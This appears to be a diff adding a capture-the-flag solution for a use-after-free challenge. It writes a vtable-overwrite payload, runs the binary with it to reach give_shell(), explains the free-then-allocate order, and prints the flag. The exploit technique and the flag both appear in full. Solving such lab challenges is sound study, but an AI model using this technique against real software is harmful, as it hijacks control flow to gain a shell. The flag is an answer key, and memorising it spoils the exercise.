@@ -1,0 +1,7 @@
+$ echo 'h\x15@\x00\x00\x00\x00\x00' > pay
+$ ./uaf 24 pay
+
+"pay" holds the vtable of Human that points to give_shell()
+you want to free then read twice (that way it doesn't segfault at call for Man) then call use
+
+yay_f1ag_aft3r_pwning
